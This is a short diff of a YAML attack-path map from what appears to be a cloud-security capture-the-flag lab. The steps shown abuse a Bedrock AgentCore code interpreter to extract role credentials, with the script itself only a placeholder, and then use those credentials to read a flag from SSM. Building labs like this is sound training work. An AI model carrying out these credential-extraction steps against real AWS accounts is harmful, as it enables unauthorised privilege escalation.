@@ -86,7 +86,7 @@ attackMap:
       command: 'aws bedrock-agentcore invoke-code-interpreter --code-interpreter-id pl-prod-bedrock-002-to-admin-target-interpreter
         --session-id <SESSION_ID> --name executeCode --arguments ''{"code": "<extraction_script>", "language": "python"}'''
     - description: Verify admin access with extracted credentials
-      command: AWS_ACCESS_KEY_ID=<extracted> AWS_SECRET_ACCESS_KEY=<extracted> AWS_SESSION_TOKEN=<extracted> aws iam list-users
+      command: AWS_ACCESS_KEY_ID=<extracted> AWS_SECRET_ACCESS_KEY=<extracted> AWS_SESSION_TOKEN=<extracted> aws ssm get-parameter --name /pathfinding-labs/flags/bedrock-002-to-admin --query 'Parameter.Value' --output text
   - from: target-role
     to: ctf-flag
     label: ssm:GetParameter
